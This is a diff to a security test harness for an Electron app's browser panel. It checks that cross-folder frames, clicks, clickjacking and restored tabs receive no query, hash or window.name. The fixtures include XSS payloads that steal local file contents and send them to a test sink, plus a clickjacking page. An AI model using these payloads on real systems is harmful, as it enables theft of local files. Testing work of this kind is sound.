@@ -36,7 +36,16 @@
 //        opens it, without its query and hash (another top-level tree); a real click inside the same tree keeps them (link f).
 //   L2-5 after a refused navigation the tab still shows the page it stayed on, as file://.
 //   L2-3 (function) a never-added new Image(), an element given its address before it is added, an open shadow root and a srcdoc frame are mapped.
-import { mkdirSync, mkdtempSync, symlinkSync, writeFileSync } from 'node:fs';
+// IDX-1360, review 3. THE RULE: a page of another folder that a local page causes to load, in any frame and by any means, gets no input
+// that page chose (no query, no hash, empty window.name). Each reviewer probe must now fail to read:
+//   L3-1 frames (no click): a hash-echo frame in a folder the owner opened (rule b), in the same tree (rule c), in an open project (rule a,
+//        a real project), a named-target link .click(), a sandboxed frame navigating itself; controls: a folder in no rule, srcdoc top.location
+//   L3-2 a clickjacked click on a full-page transparent link into the same tree   L3-3 window.name reads empty after a cross-folder click
+//   L3-4 after a REAL restart, a tab a page moved elsewhere restores without query or hash and its folder is not "opened by the owner"
+//   L3-5 a sandboxed frame keeps its sandbox (opaque origin, no fetch) when it navigates itself to another folder, and when framed so
+// The lab view is made at least 1600x1000 so real mouse clicks land where meant; the owner's design explorer (a read-only copy, when it
+// exists on this Mac) switches builds and opens one by real mouse clicks.
+import { chmodSync, cpSync, existsSync, mkdirSync, mkdtempSync, readFileSync, symlinkSync, writeFileSync } from 'node:fs';
 import { crc32, deflateSync } from 'node:zlib';
 import { createServer } from 'node:http';
 import { tmpdir } from 'node:os';
@@ -260,7 +269,7 @@ window.__att = (async () => {
     viaSymlinkDir: await img('pics/passport.png'),
   };
   out.cssVar = getComputedStyle(document.documentElement).getPropertyValue('--pic-token');
-  await frame(${JSON.stringify(R + join(VICTIM, 'index.html'))} + '?q=1#h', 'acme');
+  await frame(${JSON.stringify(R + join(VICTIM, 'index.html'))}, 'acme'); // IDX-1360: no query or hash (a cross-folder frame carrying one is refused)
   await new Promise((r) => setTimeout(r, 800));
   const leaked = (msgs.find((m) => m.origin.startsWith('idx-page://') && m.origin !== location.origin) || {}).origin || null;
   out.leakedToken = leaked;
@@ -303,12 +312,19 @@ async function realClick(C, selector) {
 }
 
 let run;
-const stop = stallWatch(240000, async () => { if (run) await run.close(); });
+const stop = stallWatch(600000, async () => { if (run) await run.close(); });
 try {
   step('launch');
   run = await launch(DIR, PORTS);
   const host = await hostRpc(DIR);
   const proj = await host.call('project.createSandbox', { asProject: true, name: 'page scope' });
+  // IDX-1360 (rule a): a real project folder, open in the app, with a hash-echo page and a secret
+  const PROJ = join(HOME, 'code', 'acme-site');
+  w(join(PROJ, 'echo.html'), '<!doctype html><title>proj-echo</title><body>PROJ<script>document.write(decodeURIComponent(location.hash.slice(1)))</script></body>');
+  w(join(PROJ, 'plain.html'), '<!doctype html><title>proj-plain</title><body>PROJ-PLAIN-OK</body>');
+  w(join(PROJ, 'notes.json'), '{"k":"PROJ-SECRET"}');
+  const realProject = await host.call('project.create', { path: PROJ });
+  log('rule (a) project:', realProject?.id, PROJ);
   host.close();
   // IDX-1357: a chat in the project, so the Browser panel shows beside it for the pictures (seeded while the app is closed).
   await run.close();
@@ -392,7 +408,9 @@ try {
   await until('embed probe defined', () => EP.eval('typeof window.__embedProbe === "object"'), WAIT);
   const er = await EP.eval('window.__embedProbe');
   log('embed probe:', JSON.stringify(er, null, 1));
-  const frame = (name) => (frames ?? []).find((f) => f.name === name);
+  // IDX-1360: a cross-folder frame's window.name is cleared (the rule), so frames that show another folder are found by that folder
+  const SHOWS = { 'a-file-url': '/sites/alpha/', 'b-climbing': '/sites/beta/', 'nested-gamma': '/sites/gamma/', 'e-script-built': '/sites/delta/', 'g-json-built': '/sites/eps/' };
+  const frame = (name) => (frames ?? []).find((f) => f.name === name) ?? (SHOWS[name] ? (frames ?? []).find((f) => f.url.includes(SHOWS[name])) : undefined);
   const shows = (name, mark) => !!frame(name)?.text.includes(mark);
 
   step('embedded pages from other folders render');
@@ -448,7 +466,7 @@ try {
   // IDX-1360: a REAL click (the page cannot make one; a script .click() no longer opens another folder's page).
   await realClick(EP, '#lnk');
   EP.close();
-  const BETA_URL = `${href(join(SITES, 'beta', 'index.html'))}?from=report#keep`; // same top-level tree: query and hash kept
+  const BETA_URL = href(join(SITES, 'beta', 'index.html')); // IDX-1360 (the rule): opens, without the query and hash the report gave it
   const linkTabs = await until('link opened beta', async () => {
     const urls = await run.main.eval(`__idxWindows.browserState(${JSON.stringify(proj.id)}).tabs.map((t) => t.url)`);
     return urls.includes(BETA_URL) ? urls : null;
@@ -585,6 +603,202 @@ try {
     check('L2-3 an image in a srcdoc frame (the preload runs in frames that inherit the page\'s origin) loads', l23?.srcdocMarkup === 'load 11x13', l23);
   }
   check('L2-1 nothing any proof sent reached the sink', hits.filter((h) => h.url.startsWith('/l2/')).length === 0, hits.filter((h) => h.url.startsWith('/l2/')));
+
+  // ===== IDX-1360 review 3: the rule, in every frame =====
+  step('L3 setup: a big lab view, the probe pages');
+  await run.main.eval(`__idxWindows.setBounds(${JSON.stringify(first.id)}, {x:0,y:0,width:3600,height:1500})`);
+  await M.eval(`window.__idxTest.prefs.getState().update({ browserStart: '', linkMode: 'panel' })`);
+  await M.eval(`(() => { if (!document.querySelector('[data-testid=native-view-host]')) document.querySelector('button[data-panel-toggle="browser"]')?.click(); return true; })()`);
+  const OTHER = join(HOME, 'Downloads', 'other');
+  const echoPage = (t) => `<!doctype html><title>${t}</title><body>${t}<script>document.write(decodeURIComponent(location.hash.slice(1)))</script></body>`;
+  w(join(OTHER, 'echo.html'), echoPage('other-echo'));
+  w(join(OTHER, 'notes.json'), '{"k":"DL-OTHER-SECRET"}');
+  // L3-5: a page that tells its parent what origin it has and whether it can read its own folder
+  w(join(OTHER, 'sbx.html'), '<!doctype html><title>other-sbx</title><body>SBX<script>fetch("notes.json").then((r) => r.text()).then((t) => "READ " + t, (e) => "BLOCKED " + e.message).then((f) => parent.postMessage({ sbx: { self: String(self.origin), loc: location.origin, fetch: f, hash: location.hash, name: window.name } }, "*"))</script></body>');
+  const MUSIC = join(HOME, 'Music', 'site');
+  w(join(MUSIC, 'echo.html'), echoPage('music-echo'));
+  w(join(MUSIC, 'notes.json'), '{"k":"MUSIC-SECRET"}');
+  w(join(DOCS, 'name.html'), '<!doctype html><title>docs-name</title><body><script>document.title = "name=" + window.name + "|" + location.search + location.hash</script></body>');
+  w(join(OTHER, 'name.html'), '<!doctype html><title>other-name</title><body><script>parent.postMessage({ framedName: window.name, addr: location.search + location.hash }, "*")</script></body>');
+  const MOVIES = join(HOME, 'Movies', 'site');
+  w(join(MOVIES, 'page.html'), '<!doctype html><title>movies-page</title><body>MOVIES<script>document.write(decodeURIComponent(location.hash.slice(1)))</script></body>');
+  w(join(MOVIES, 'plain.html'), '<!doctype html><title>movies-plain</title><body>MOVIES-PLAIN-OK</body>');
+  w(join(MOVIES, 'notes.json'), '{"k":"MOVIES-SECRET"}');
+  const P3 = (tag) => encodeURIComponent(`<img src=x onerror="new Image().src='${SINK}/l3/${tag}-ran?o='+encodeURIComponent(location.origin);fetch('notes.json').then(r=>r.text()).then(t=>{new Image().src='${SINK}/l3/${tag}-read?d='+encodeURIComponent(t)})">`);
+  const l3 = (tag) => hits.filter((h) => h.url.startsWith(`/l3/${tag}`)).map((h) => decodeURIComponent(h.url).slice(0, 170));
+  const J = JSON.stringify;
+  const E_OTHER = R + join(OTHER, 'echo.html'), E_DOCS = R + join(DOCS, 'echo.html'), E_MUSIC = R + join(MUSIC, 'echo.html'), E_PROJ = R + join(PROJ, 'echo.html');
+  w(join(ATT, 'l3.html'), `<!doctype html><title>L3 attacker</title><body style="margin:0">
+<a id="named" href="${R + join(DOCS, 'name.html')}?n=1#nm" style="display:block;width:400px;height:80px;background:#335">named</a>
+<a id="movies" href="${R + join(MOVIES, 'page.html')}?q=1#${P3('restore')}" style="display:block;width:400px;height:80px;background:#353">movies</a>
+<iframe name="tgt" style="width:200px;height:50px"></iframe> <a id="tgtlink" target="tgt" href="${E_DOCS}#${P3('named-target')}">t</a>
+<script>
+window.name = 'L3NAME-SECRET';
+const msgs = []; addEventListener('message', (e) => msgs.push(e.data));
+const fr = (u, extra) => new Promise((r) => { const f = document.createElement('iframe'); if (extra) extra(f); f.onload = () => r('load'); setTimeout(() => r('timeout'), 3000); f.src = u; document.body.append(f); });
+window.__l3frames = async () => ({
+  sameTreeFrame: await fr(${J(E_OTHER)} + '?q=1#' + ${J(P3('frc'))}),
+  openedFolderFrame: await fr(${J(E_DOCS)} + '#' + ${J(P3('frb'))}),
+  projectFrame: await fr(${J(E_PROJ)} + '#' + ${J(P3('fra'))}),
+  projectPlain: await fr(${J(R + join(PROJ, 'plain.html'))}, (f) => { f.name = 'proj-plain'; }),
+  controlNotAllowedFrame: await fr(${J(E_MUSIC)} + '#' + ${J(P3('frx'))}),
+  nestedFrame: await fr(${J(R + join(OTHER, 'name.html'))}, (f) => { f.name = 'FRAME-NAME-SECRET'; }),
+  sandboxedSelfNav: await new Promise((r) => { const f = document.createElement('iframe'); f.sandbox = 'allow-scripts'; f.srcdoc = '<script>location.href=' + JSON.stringify(${J(E_OTHER)} + '#' + ${J(P3('sbx'))}) + '<\\/script>'; document.body.append(f); setTimeout(() => r('sent'), 2500); }),
+  sandboxedSelfNavPlain: await new Promise((r) => { const f = document.createElement('iframe'); f.sandbox = 'allow-scripts'; f.srcdoc = '<script>location.href=' + JSON.stringify(${J(R + join(OTHER, 'sbx.html'))}) + '<\\/script>'; document.body.append(f); setTimeout(() => r('sent'), 2500); }),
+  sandboxedInitial: await fr(${J(R + join(OTHER, 'sbx.html'))}, (f) => { f.sandbox = 'allow-scripts'; }),
+  srcdocTopNav: await new Promise((r) => { const f = document.createElement('iframe'); f.srcdoc = '<script>top.location.href=' + JSON.stringify(${J(E_DOCS)} + '#' + ${J(P3('top'))}) + '<\\/script>'; document.body.append(f); setTimeout(() => r('sent'), 1500); }),
+});
+window.__l3msgs = () => msgs;
+</script></body>`);
+  w(join(ATT, 'l3jack.html'), `<!doctype html><title>L3 jack</title><body style="margin:0;height:100vh;font:16px sans-serif">
+<p>Owner-looking UI. Click Continue.</p><button id="fake" style="position:absolute;left:300px;top:300px;width:200px;height:60px">Continue</button>
+<a id="jack" href="${E_OTHER}?q=1#${P3('jack')}" style="position:fixed;inset:0;opacity:0;z-index:9"></a></body>`);
+  const openPage = async (file, title) => {
+    await M.eval(`window.idx.browser.open(${J(proj.id)}, ${J(href(file))})`);
+    const t = await until(title, async () => (await (await fetch(`http://127.0.0.1:${PORTS.cdp}/json/list`)).json()).filter((x) => x.type === 'page' && x.title === title).pop() ?? null, WAIT);
+    const C = await Cdp.open(t.webSocketDebuggerUrl);
+    await until(`${title} ready`, () => C.eval('document.readyState === "complete"'), WAIT);
+    // real mouse clicks need a real-sized page: the panel view when it is big enough, else an emulated 1600x1000 viewport
+    const vp = await C.eval('({ w: innerWidth, h: innerHeight })');
+    if (vp.w < 1600 || vp.h < 1000) await C.send('Emulation.setDeviceMetricsOverride', { width: 1600, height: 1000, deviceScaleFactor: 1, mobile: false });
+    C.viewport = await C.eval('({ w: innerWidth, h: innerHeight })');
+    C.native = vp;
+    return C;
+  };
+  const titles = () => run.main.eval(`(() => { const { webContents } = process.mainModule.require('electron'); return webContents.getAllWebContents().map((w) => w.getTitle()); })()`);
+  const allFrames = () => run.main.eval(`(async () => { const { webContents } = process.mainModule.require('electron'); const out = [];
+    for (const w of webContents.getAllWebContents()) for (const f of w.mainFrame.framesInSubtree) { if (!f.parent) continue;
+      out.push({ top: w.getTitle(), name: f.name, url: f.url.replace(/^idx-page:\\/\\/[0-9a-f]+/, 'idx-page://<tok>').slice(-80), text: await f.executeJavaScript('document.body ? document.body.innerText.slice(0, 80) : ""').catch(() => '') }); }
+    return out; })()`);
+  const held = (tag, ms = 1500) => hold(`no ${tag} payload ran`, async () => l3(tag).length === 0, ms);
+
+  step('L3-1 no click: frames into other folders carry nothing the page chose');
+  let C = await openPage(join(ATT, 'l3.html'), 'L3 attacker');
+  log('L3 view:', JSON.stringify({ native: C.native, used: C.viewport }));
+  check('L3 setup: the lab page is at least 1600x1000 (real clicks land where meant)', C.viewport.w >= 1600 && C.viewport.h >= 1000, { native: C.native, used: C.viewport });
+  const fr = await C.eval('window.__l3frames()');
+  const quiet = await held('fr', 2000) && await held('sbx', 1) && await held('top', 1);
+  const l3msgs = await C.eval('window.__l3msgs()');
+  const fr3 = await allFrames();
+  log('L3 frames:', JSON.stringify({ fr, msgs: l3msgs, frames: fr3.filter((f) => f.top === 'L3 attacker') }));
+  check('L3-1 rule (c) same tree: a hash-echo frame in ~/Downloads/other runs nothing, reads nothing', quiet && l3('frc').length === 0, l3('frc'));
+  check('L3-1 rule (b) a folder the owner opened: a hash-echo frame runs nothing', l3('frb').length === 0, l3('frb'));
+  check('L3-1 rule (a) setup: a page of a real open project frames from another tree (plain page renders)', fr3.some((f) => f.text.includes('PROJ-PLAIN-OK')), fr3.filter((f) => /acme-site/.test(f.url)));
+  check('L3-1 rule (a) an open project: a hash-echo frame runs nothing', l3('fra').length === 0, l3('fra'));
+  check('L3-1 control: a folder in no rule is not framed at all', l3('frx').length === 0 && !fr3.some((f) => f.text.includes('music-echo')), l3('frx'));
+  check('L3-1 a sandboxed frame navigating itself to another folder\'s page with a payload runs nothing', l3('sbx').length === 0, l3('sbx'));
+  const stillAttacker = await C.eval('document.title === "L3 attacker" && location.pathname.endsWith("/l3.html")').catch(() => false);
+  check('L3-1 control: srcdoc top.location without a click moves nothing', l3('top').length === 0 && stillAttacker, { hits: l3('top'), stillAttacker });
+  const framedName = l3msgs.find((m) => m && 'framedName' in m);
+  check('L3-3 a cross-folder frame reads an empty window.name (its name attribute was FRAME-NAME-SECRET) and no address input', !!framedName && framedName.framedName === '' && framedName.addr === '', framedName ?? l3msgs);
+  const sbxMsgs = l3msgs.filter((m) => m && m.sbx).map((m) => m.sbx);
+  log('L3-5 sandboxed frames:', JSON.stringify(sbxMsgs));
+  check('L3-5 sandboxed frames that reach another folder\'s page (self-navigated and framed so) keep the sandbox: opaque origin, own folder unreadable', sbxMsgs.length >= 1 && sbxMsgs.every((x) => x.self === 'null' && x.fetch.startsWith('BLOCKED')), sbxMsgs);
+  await C.eval(`document.getElementById('tgtlink').click(), true`);
+  check('L3-1 a named-target link .click() (no real click) into a frame runs nothing', await held('named-target', 2000), l3('named-target'));
+  C.close();
+
+  step('L3-2 a clickjacked click into the same tree loads the page without the payload');
+  C = await openPage(join(ATT, 'l3jack.html'), 'L3 jack');
+  await realClick(C, '#fake');
+  C.close();
+  const OTHER_ECHO = href(join(OTHER, 'echo.html'));
+  const jacked = await until('clickjacked page', async () => { const t = await pageTab(); return t.urls.includes(OTHER_ECHO) ? t.urls : null; }, 8000).catch(() => null);
+  const quietJack = await held('jack', 2000);
+  check('L3-2 the clicked page opens (the click was real) at its bare file:// address', !!jacked, jacked ?? (await pageTab()).urls);
+  check('L3-2 its payload never ran: same-tree query and hash are dropped too', quietJack && l3('jack').length === 0, l3('jack'));
+
+  step('L3-3 window.name and the address after an allowed cross-folder click');
+  C = await openPage(join(ATT, 'l3.html'), 'L3 attacker');
+  await realClick(C, '#named');
+  C.close();
+  const named = await until('name page', async () => (await titles()).find((t) => t.startsWith('name=')) ?? null, 8000).catch(() => null);
+  check('L3-3 the clicked page reads an empty window.name, no query and no hash', named === 'name=|', named);
+
+  // ===== L3-4: a REAL restart =====
+  step('L3-4 a tab a page moved elsewhere, after a real restart');
+  C = await openPage(join(ATT, 'l3.html'), 'L3 attacker');
+  await realClick(C, '#movies');
+  C.close();
+  const MOVIES_URL = href(join(MOVIES, 'page.html'));
+  await until('movies page', async () => ((await pageTab()).urls.includes(MOVIES_URL) ? true : null), 8000).catch(() => null);
+  const quietMovies = await held('restore', 1500);
+  check('L3-4 setup: the clicked page opened at its bare address, payload dropped', (await pageTab()).urls.includes(MOVIES_URL) && quietMovies, (await pageTab()).urls);
+  const movieTab = (await run.main.eval(`__idxWindows.browserState(${J(proj.id)}).tabs`)).find((t) => t.url === MOVIES_URL);
+  if (movieTab) await M.eval(`window.idx.browser.activate(${J(movieTab.id)})`).catch(() => {});
+  await run.close();
+  run = undefined;
+  await until('debug port free (restart)', async () => { try { await fetch(`http://127.0.0.1:${PORTS.cdp}/json/version`); return false; } catch { return true; } }, WAIT);
+  // the saved tab list as written to disk (browser-state.json, wherever the scratch app keeps its user data)
+  const savedFiles = (await import('node:fs')).readdirSync(DIR, { recursive: true }).map(String).filter((f) => f.endsWith('browser-state.json') && !f.includes('home'));
+  const savedText = savedFiles.map((f) => { try { return readFileSync(join(DIR, f), 'utf8'); } catch { return ''; } }).join('\n');
+  log('saved browser state files:', JSON.stringify(savedFiles));
+  check('L3-4 the saved tab for the clicked page has no query or hash and is marked page-reached', savedText.includes(`"url":${J(MOVIES_URL)}`) && /"byPage":true/.test(savedText) && !savedText.includes('restore-ran'), savedFiles);
+  run = await launch(DIR, PORTS);
+  const first2 = await until('first window (restart)', async () => (await run.main.eval('__idxWindows.list()'))[0], WAIT);
+  const M2 = await rendererFor(PORTS, first2.id);
+  await openAllProjects(M2);
+  await until('project known (restart)', () => M2.eval(`!!window.__idxTest.getState().projects[${J(proj.id)}]`), WAIT);
+  await run.main.eval(`__idxWindows.setBounds(${J(first2.id)}, {x:0,y:0,width:3600,height:1500})`);
+  await M2.eval(`(() => { const s = window.__idxTest; s.setState({ activeProjectId: ${J(proj.id)} }); return true; })()`).catch(() => {});
+  await M2.eval(`window.__idxTest.prefs.getState().update({ browserStart: '', linkMode: 'panel' })`);
+  await M2.eval(`(() => { if (!document.querySelector('[data-testid=native-view-host]')) document.querySelector('button[data-panel-toggle="browser"]')?.click(); return true; })()`);
+  const restored = await until('restored tabs', async () => { const u = await run.main.eval(`__idxWindows.browserState(${J(proj.id)}).tabs.map((t) => t.url)`).catch(() => []); return u.includes(MOVIES_URL) ? u : null; }, WAIT).catch(() => null);
+  // show the restored tab, so it loads (a restored tab loads on first show)
+  const rtab = (await run.main.eval(`__idxWindows.browserState(${J(proj.id)}).tabs`).catch(() => [])).find((t) => t.url === MOVIES_URL);
+  if (rtab) await M2.eval(`window.idx.browser.activate(${J(rtab.id)})`).catch(() => {});
+  const restoredLoad = await until('restored movies page loaded', async () => (await run.main.eval(`(() => { const { webContents } = process.mainModule.require('electron'); const w = webContents.getAllWebContents().find((x) => x.getTitle() === 'movies-page'); return w ? w.getURL().replace(/^idx-page:\\/\\/[0-9a-f]+/, 'idx-page://<tok>') : null; })()`)) || null, 15000).catch(() => null);
+  log('L3-4 restored:', JSON.stringify({ restored, restoredLoad }));
+  check('L3-4 the restored tab is the clicked page at its bare address', !!restored && restored.includes(MOVIES_URL), restored);
+  check('L3-4 the restored page loaded without query or hash, and its payload never ran', !!restoredLoad && !/[?#]/.test(restoredLoad) && await held('restore', 1500), { restoredLoad, hits: l3('restore') });
+  // restoring did not make ~/Movies/site a folder "the owner opened": a page in ~/Downloads still may not frame it
+  await M2.eval(`window.idx.browser.open(${J(proj.id)}, ${J(href(join(ATT, 'l3.html')))})`);
+  const t2 = await until('L3 attacker (restart)', async () => (await (await fetch(`http://127.0.0.1:${PORTS.cdp}/json/list`)).json()).filter((x) => x.type === 'page' && x.title === 'L3 attacker').pop() ?? null, WAIT);
+  const C2 = await Cdp.open(t2.webSocketDebuggerUrl);
+  await until('L3 attacker ready (restart)', () => C2.eval('document.readyState === "complete"'), WAIT);
+  await C2.eval(`new Promise((r) => { const f = document.createElement('iframe'); f.name = 'movies-frame'; f.onload = () => r(1); setTimeout(() => r(0), 3000); f.src = ${J(R + join(MOVIES, 'plain.html'))}; document.body.append(f); })`);
+  C2.close();
+  const mframes = (await run.main.eval(`(async () => { const { webContents } = process.mainModule.require('electron'); const out = []; for (const w of webContents.getAllWebContents()) for (const f of w.mainFrame.framesInSubtree) if (f.name === 'movies-frame') out.push(await f.executeJavaScript('document.body ? document.body.innerText : ""').catch(() => '')); return out; })()`)) ?? [];
+  check('L3-4 restoring did not add the folder to "opened by the owner": a page of another tree still cannot frame it', mframes.length >= 1 && !mframes.some((t) => t.includes('MOVIES-PLAIN-OK')), mframes);
+
+  // ===== the owner's design explorer, by real mouse clicks =====
+  step('owner\'s design explorer (read-only copy, same layout), real mouse clicks');
+  const realHome = process.env.HOME;
+  const EXP_SRC = join(realHome, 'Library/Caches/rahul-reset/idx-llm-lab/research/DESIGN-EXPLORER-22NOV.html');
+  const BUILDS = 'Library/Caches/rahul-reset/outreach/research/stunning-sites-2026-11/skills-matrix-22nov/builds';
+  if (!existsSync(EXP_SRC) || !existsSync(join(realHome, BUILDS))) log('design explorer not on this Mac: skipped');
+  else {
+    cpSync(join(realHome, BUILDS), join(HOME, BUILDS), { recursive: true });
+    const EXP = join(HOME, 'Library/Caches/rahul-reset/idx-llm-lab/research/DESIGN-EXPLORER-22NOV.html');
+    w(EXP, readFileSync(EXP_SRC, 'utf8').split(`${realHome}/`).join(`${HOME}/`));
+    chmodSync(EXP, 0o444);
+    await M2.eval(`window.idx.browser.open(${J(proj.id)}, ${J(href(EXP))})`);
+    const te = await until('explorer', async () => (await (await fetch(`http://127.0.0.1:${PORTS.cdp}/json/list`)).json()).filter((x) => x.type === 'page' && x.title === 'Design Explorer').pop() ?? null, WAIT);
+    const E = await Cdp.open(te.webSocketDebuggerUrl);
+    await until('explorer ready', () => E.eval('document.readyState === "complete" && document.querySelectorAll(".item").length > 0'), WAIT);
+    const vp = await E.eval('({ w: innerWidth, h: innerHeight })');
+    if (vp.w < 1600 || vp.h < 1000) await E.send('Emulation.setDeviceMetricsOverride', { width: 1600, height: 1000, deviceScaleFactor: 1, mobile: false });
+    const buildFrames = () => run.main.eval(`(async () => { const { webContents } = process.mainModule.require('electron'); const w = webContents.getAllWebContents().find((x) => x.getTitle() === 'Design Explorer'); if (!w) return [];
+      return Promise.all(w.mainFrame.framesInSubtree.filter((f) => f.parent).map(async (f) => ({ b: f.url.split('/builds/')[1] ?? f.url.slice(0, 60), origin: f.origin, n: await f.executeJavaScript('document.body ? document.body.innerText.length : 0').catch(() => -1) }))); })()`);
+    const firstB = await until('first build renders', async () => { const f = await buildFrames(); return f.some((x) => x.n > 100) ? f : null; }, 15000).catch(() => []);
+    check('explorer: the first build renders in its own origin', firstB.some((x) => x.n > 100), firstB);
+    const ids = await E.eval('[...document.querySelectorAll(".item")].map((x) => x.dataset.i)');
+    const seen = new Set(firstB.map((x) => x.b));
+    for (const k of [2, 3]) {
+      const before = (await buildFrames()).map((x) => x.b).join();
+      await realClick(E, `.item[data-i="${ids[k]}"]`);
+      const after = await until(`item ${k} switches the build`, async () => { const f = await buildFrames(); return f.length && f.map((x) => x.b).join() !== before && f.some((x) => x.n > 100) ? f : null; }, 10000).catch(() => null);
+      check(`explorer: a real mouse click on list item ${k + 1} switches the frame to another build, which renders`, !!after, after ?? (await buildFrames()));
+      for (const x of after ?? []) seen.add(x.b);
+    }
+    const openHref = await E.eval('document.getElementById("open").href');
+    await realClick(E, '#open');
+    E.close();
+    const openedB = await until('open opens the build', async () => { const u = await run.main.eval(`__idxWindows.browserState(${J(proj.id)}).tabs.map((t) => t.url)`); return u.find((x) => /\/builds\/.*\/v1\.html$/.test(x)) ?? null; }, 10000).catch(() => null);
+    const openedText = await run.main.eval(`(async () => { const { webContents } = process.mainModule.require('electron'); const w = webContents.getAllWebContents().find((x) => /\\/builds\\/.*\\/v1\\.html$/.test(x.getURL())); return w ? w.executeJavaScript('document.body.innerText.length') : 0; })()`).catch(() => 0);
+    check('explorer: a real mouse click on "Open in new tab" opens that build (its file:// address, it renders)', !!openedB && openedB.endsWith(openHref.split('/builds/')[1] ?? '?') && openedText > 100, { openedB, openHref: openHref.slice(-60), openedText });
+  }
+  check('L3 nothing any proof sent reached the sink', hits.filter((h) => h.url.startsWith('/l3/')).length === 0, hits.filter((h) => h.url.startsWith('/l3/')));
 } catch (err) {
   check('harness ran to the end', false, String(err?.stack ?? err).slice(0, 600));
   if (run) log('app output tail:', run.output().slice(-1500));
